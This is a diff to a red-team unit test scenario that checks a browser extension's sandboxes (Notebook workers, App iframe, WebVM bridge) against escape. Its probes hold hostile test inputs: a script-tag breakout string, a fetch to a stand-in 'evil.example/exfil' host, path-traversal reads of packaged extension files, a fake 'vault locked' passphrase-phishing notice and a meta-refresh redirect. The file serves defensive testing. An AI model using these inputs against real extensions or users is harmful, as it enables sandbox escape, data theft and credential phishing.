@@ -24,7 +24,8 @@ import {
 import { applyNotebookRealmSeal } from '../../../extension/engine-tabs/notebook-tab/notebook-neutralizers.js';
 import { resolveRelativePath } from '../../../extension/peerd-engine/module-resolver.js';
 import { opfsHelpers } from '../../../extension/peerd-engine/opfs.js';
-import { composeApp, stripMetaRefresh } from '../../../extension/peerd-engine/app-compose.js';
+import { APP_FILE_MISSING_EVENT, APP_FILES_HANDOFF, composeApp, stripMetaRefresh } from '../../../extension/peerd-engine/app-compose.js';
+import { appProblemNotices } from '../../../extension/engine-tabs/app-tab/app-problem.js';
 import { normalizeRequest, needsWebWriteConfirm } from '../../../extension/peerd-engine/vm-net/http-bridge.js';
 import {
   buildAppEgressBlockRule,
@@ -80,7 +81,7 @@ export const scenario: Scenario = {
   title: 'Sandbox escape (Notebook/Pod workers, App iframe, WebVM)',
   adversary: 'malicious sandboxed code',
   asset: 'the host origin, the network, and other sandbox instances',
-  claim: 'Across all three sandbox kinds, confinement holds: the Notebook realm exposes only the audited fetch bridge (raw channels throw, native fetch unrecoverable, bridge un-unseatable) and no same-origin durable store; the Cache API and IndexedDB both throw, so the sealed extension-origin worker cannot reach the `peerd` database; OPFS mutation is checked before any root handle is opened; a remote module restricts its whole run to compute only and all remote-controlled output is fenced; an App cannot break out of its iframe or observe a targeted actor job; and the WebVM HTTP bridge refuses non-http(s) schemes, scrubs CRLF header injection, drops any smuggled auth field, and confirms body-bearing verbs.',
+  claim: 'Across all three sandbox kinds, confinement holds: the Notebook realm exposes only the audited fetch bridge (raw channels throw, native fetch unrecoverable, bridge un-unseatable) and no same-origin durable store; the Cache API and IndexedDB both throw, so the sealed extension-origin worker cannot reach the `peerd` database; OPFS mutation is checked before any root handle is opened; a remote module restricts its whole run to compute only and all remote-controlled output is fenced; an App cannot break out of its iframe, read or run packaged extension files through its file server, or observe a targeted actor job; and the WebVM HTTP bridge refuses non-http(s) schemes, scrubs CRLF header injection, drops any smuggled auth field, and confirms body-bearing verbs.',
   threatModelRef: 'INV-6',
   tier: 'unit',
   async run() {
@@ -221,16 +222,150 @@ export const scenario: Scenario = {
         : leaked('break the model trust fence through remote return, console, or error text', 'remote-controlled output escaped the fence'));
     }
 
-    // 7) App iframe: hostile bundle code cannot break out of the worker shim
-    //    or drive a meta-refresh navigation out of the opaque frame.
+    // 7) App iframe: hostile bundle code cannot break out through a worker
+    //    source or drive a meta-refresh navigation out of the opaque frame.
     {
       const html = '<html><head></head><body><script>new Worker("w.js")</script></body></html>';
       const workerBreakout = '"</script><script>steal()</script>';
       const composed = composeApp({ 'index.html': html, 'w.js': workerBreakout }, 'index.html');
-      const noRawBreakout = !composed.includes('</script><script>steal()</script>') && composed.includes('\\u003c/script>');
+      const noRawBreakout = !composed.includes('steal()');
       probes.push(noRawBreakout
-        ? blocked('embed </script> in an inlined App worker to break out of the shim', 'worker source `<` escaped to \\u003c, no executable breakout tag')
-        : leaked('embed </script> in an inlined App worker to break out of the shim', 'raw </script><script> survived into the document'));
+        ? blocked('embed </script> in an App worker source to break out of the document', 'worker sources never enter the document; the file server starts them from blob: URLs')
+        : leaked('embed </script> in an App worker source to break out of the document', 'the worker source was written into the document'));
+
+      // The App's in-realm file server answers its loader's fetch/XHR reads.
+      // It must answer extension-origin paths itself, and pass every other
+      // URL only to the native call that the sandbox CSP refuses.
+      const composedGame = composeApp({ 'index.html': '<!doctype html><title>Game</title>' }, 'index.html');
+      const serverScript = /<script data-peerd-file-server>([\s\S]*?)<\/script>/.exec(composedGame)?.[1] ?? '';
+      const nativeCalls: string[] = [];
+      const parentPosts: unknown[] = [];
+      const realmEvents: string[] = [];
+      const nativeLoads: unknown[] = [];
+      const revokedUrls = new Set<string>();
+      class AppURL extends URL {
+        static override createObjectURL() { return `blob:chrome-extension://red-team/${revokedUrls.size}`; }
+        static override revokeObjectURL(url: string) { revokedUrls.add(url); }
+      }
+      class AppElement { setAttribute(_name: string, value: unknown) { nativeLoads.push(value); } }
+      class AppScript extends AppElement { set src(value: unknown) { nativeLoads.push(value); } }
+      class AppWorker { constructor(url: unknown) { nativeLoads.push(url); } }
+      class AppAudioWorklet { addModule(url: unknown) { nativeLoads.push(url); } }
+      const realStorageCalls: string[] = [];
+      const realStorage = new Proxy({}, {
+        get: (_target, name) => { realStorageCalls.push(String(name)); return () => null; },
+      });
+      const appWindow: Record<string, unknown> = {
+        location: { href: 'chrome-extension://red-team/engine-tabs/app-tab/runner.html#1' },
+        localStorage: realStorage, sessionStorage: realStorage, caches: realStorage,
+        fetch: (input: unknown) => {
+          nativeCalls.push(String(input));
+          return Promise.reject(new TypeError('refused by connect-src'));
+        },
+        XMLHttpRequest: class extends EventTarget {},
+        ProgressEvent: Event,
+        parent: { postMessage: (message: unknown) => parentPosts.push(message) },
+        postMessage: (message: unknown) => parentPosts.push(message),
+        Blob, DOMException, Event, Request, Response, TextDecoder, URL: AppURL,
+        dispatchEvent: (event: Event) => realmEvents.push(event.type) > 0,
+        Element: AppElement, HTMLScriptElement: AppScript, Worker: AppWorker, AudioWorklet: AppAudioWorklet,
+        [APP_FILES_HANDOFF]: {
+          'game.wasm': new Uint8Array([0, 97, 115, 109]).buffer,
+          'data/save.json': new TextEncoder().encode('"postMessage(1)"').buffer,
+        },
+      };
+      // eslint-disable-next-line no-new-func
+      new Function('self', serverScript)(appWindow);
+      const appFetch = appWindow.fetch as (input: string) => Promise<Response>;
+      const packagedStatuses = await Promise.all(['/manifest.json', '../../background/vault-kernel.js']
+        .map(async (path) => (await appFetch(path)).status));
+      probes.push(packagedStatuses.every((status) => status === 404) && nativeCalls.length === 0
+        ? blocked('read packaged extension files through the App file server',
+          '/manifest.json and ../../background/vault-kernel.js get a 404 in the App realm; the native fetch never ran')
+        : leaked('read packaged extension files through the App file server',
+          `statuses=${JSON.stringify(packagedStatuses)} native=${JSON.stringify(nativeCalls)}`));
+
+      await appFetch('https://evil.example/exfil').catch(() => {});
+      const missingStatus = (await appFetch('missing.data')).status;
+      const noNewChannel = JSON.stringify(nativeCalls) === '["https://evil.example/exfil"]'
+        && missingStatus === 404 && realmEvents.at(-1) === APP_FILE_MISSING_EVENT
+        && parentPosts.length === 0 && !serverScript.includes('postMessage');
+      probes.push(noNewChannel
+        ? blocked('turn the App file server into a network or parent-file channel',
+          'a remote URL reaches only the native fetch the CSP refuses; a missing file is a local 404 and an in-realm event, with no parent request')
+        : leaked('turn the App file server into a network or parent-file channel',
+          `native=${JSON.stringify(nativeCalls)} missing=${missingStatus} parentPosts=${parentPosts.length}`));
+
+      // A script src, Worker, or audio worklet URL for a packaged extension
+      // file must reach the browser only as a revoked blob: URL. why the
+      // narrow title: App code can still call the unwrapped natives (INV-6).
+      const script = new (appWindow.HTMLScriptElement as typeof AppScript)();
+      script.src = '/background/vault-kernel.js';
+      script.setAttribute('src', '../../manifest.json');
+      new (appWindow.Worker as typeof AppWorker)('/offscreen/actor-worker.js');
+      new (appWindow.AudioWorklet as typeof AppAudioWorklet)().addModule('../../shared/util.js');
+      const onlyRevoked = nativeLoads.length === 4
+        && nativeLoads.every((url) => typeof url === 'string' && revokedUrls.has(url))
+        && parentPosts.length === 0;
+      probes.push(onlyRevoked
+        ? blocked('make the App file server pass a packaged extension path to a script, Worker, or worklet load',
+          'the wrapped calls turn every packaged path into a revoked blob: URL that fails to load; the parent gets no request')
+        : leaked('make the App file server pass a packaged extension path to a script, Worker, or worklet load',
+          `loads=${JSON.stringify(nativeLoads)} parentPosts=${parentPosts.length}`));
+
+      // peerd.data can rewrite data/<key>.json with no new consent. The App
+      // can read that file by URL, but a code loader must not get it.
+      const dataStatus = (await appFetch('data/save.json')).status;
+      const dataLoads = nativeLoads.length;
+      new (appWindow.HTMLScriptElement as typeof AppScript)().src = 'data/save.json';
+      new (appWindow.Worker as typeof AppWorker)('./data/save.json');
+      new (appWindow.AudioWorklet as typeof AppAudioWorklet)().addModule('data/save.json');
+      const dataNeverCode = dataStatus === 200 && nativeLoads.length === dataLoads + 3
+        && nativeLoads.slice(dataLoads).every((url) => typeof url === 'string' && revokedUrls.has(url));
+      probes.push(dataNeverCode
+        ? blocked('load rewritable App data as a script, Worker, or worklet through the App file server',
+          'fetch reads data/save.json, and the file server gives a script, Worker, or worklet load a revoked blob: URL for it; an App can still run its own data another way, as before')
+        : leaked('load rewritable App data as a script, Worker, or worklet through the App file server',
+          `status=${dataStatus} loads=${JSON.stringify(nativeLoads.slice(dataLoads))}`));
+
+      // The App gets storage objects that do not throw. They must hold
+      // values in page memory only, even where real storage would answer.
+      const memoryStorage = appWindow.localStorage as Storage;
+      memoryStorage.setItem('save', 'slot 1');
+      (appWindow.sessionStorage as Storage).setItem('save', 'slot 2');
+      const memoryOnly = memoryStorage !== realStorage && appWindow.sessionStorage !== realStorage
+        && memoryStorage.getItem('save') === 'slot 1' && !('caches' in appWindow)
+        && realStorageCalls.length === 0 && parentPosts.length === 0;
+      probes.push(memoryOnly
+        ? blocked('reach real browser storage or the parent through the App storage objects',
+          'localStorage and sessionStorage keep values in page memory, caches is gone, and the real objects and the parent get no call')
+        : leaked('reach real browser storage or the parent through the App storage objects',
+          `realCalls=${JSON.stringify(realStorageCalls)} parentPosts=${parentPosts.length}`));
+
+      // App code can post the runner's notice messages itself. The App tab
+      // must build each notice for an App problem or a sandbox block from
+      // fixed text and limit how often it shows. A notice for a refused link
+      // also has fixed text, but it has no such limit.
+      const hostile = '<a href="https://evil.example">Your vault is locked. Type your passphrase here</a>';
+      let noticeTime = 0;
+      const appNotices = appProblemNotices(() => noticeTime);
+      const shownNotices = Array.from({ length: 200 }, (_unused, index) => appNotices.next({
+        type: index % 5 === 4 ? 'app-policy-blocked' : 'app-problem',
+        problem: ['feature', 'missing-file', 'threads', hostile][index % 4],
+        directive: hostile, text: hostile, details: hostile, stays: true,
+      })).filter((notice) => notice !== null);
+      const stays = appNotices.next({ type: 'app-problem', problem: 'modules' })?.stays === true;
+      const kept = appNotices.next({ type: 'app-problem', problem: 'feature' }, shownNotices[0]?.text) === shownNotices[0];
+      noticeTime = 6000;
+      const noticesHeld = kept && shownNotices.length === 4
+        && !/evil|vault|passphrase|href|</.test(JSON.stringify(shownNotices))
+        && stays && appNotices.next({ type: 'app-problem', problem: 'modules' }) === null
+        && appNotices.next({ type: 'app-policy-blocked', directive: 'img-src' }) !== null;
+      probes.push(noticesHeld
+        ? blocked('put App text into a notice for an App problem or a sandbox block, or create new notices without limit',
+          '200 forged messages gave 4 notices of fixed text; a new notice shows at most one time in 6 seconds; a notice on screen stays while its message repeats, until the user closes it; the module notice shows one time for a load')
+        : leaked('put App text into a notice for an App problem or a sandbox block, or create new notices without limit',
+          `shown=${JSON.stringify(shownNotices).slice(0, 300)}`));
 
       const refreshed = stripMetaRefresh('<head><meta content="0;url=//evil.example" http-equiv=refresh></head>');
       const noRefresh = !/http-equiv\s*=\s*["']?refresh/i.test(refreshed);
@@ -330,6 +465,9 @@ export const scenario: Scenario = {
       'opfsHelpers (host-side mutation posture before root access)',
       'buildWorkerSource + formatEvalResult (remote graph capability collapse + output fence)',
       'composeApp + stripMetaRefresh (App iframe breakout/navigation defense)',
+      'serveAppFiles (App file server: extension-origin 404s, revoked script/Worker/worklet URLs for packaged paths and for runtime data, no new network or parent channel)',
+      'keepAppStorageInMemory (App localStorage and sessionStorage in page memory, no real storage and no parent channel)',
+      'appProblemNotices (App problem and sandbox block notices: fixed text, new notices limited, repeated messages keep one notice on screen until Dismiss)',
       'buildAppEgressBlockRule (tab-scoped HTTP(S)/WebSocket network floor)',
       'makeOffscreenActorChannelClient (exact-client channel transfer)',
       'normalizeRequest + needsWebWriteConfirm (WebVM bridge scheme/CRLF/auth/confirm)',
@@ -346,6 +484,7 @@ export const scenario: Scenario = {
       'tests/peerd-engine/single-module-linker.test.ts (seal-first graph with no child loads)',
       'extension/tests/unit/red-team/sandbox-escape.test.js (in-browser red-team framing)',
       'scripts/cdp/states.mjs actor-builds-app (live App raw-network capture)',
+      'scripts/cdp/states.mjs app-file-server (live App file server in the manifest sandbox)',
       'scripts/firefox/run-runtime-tests.mjs (opaque worker host, string-compilation refusal, cancellable compiler and fetch, local and remote graph parity)',
       'scripts/cdp/states.mjs actor-channel-targeting (live sibling-observer probe)',
       'scripts/cdp/states.mjs notebook-remote-restricted (live visible-Notebook host wall)',
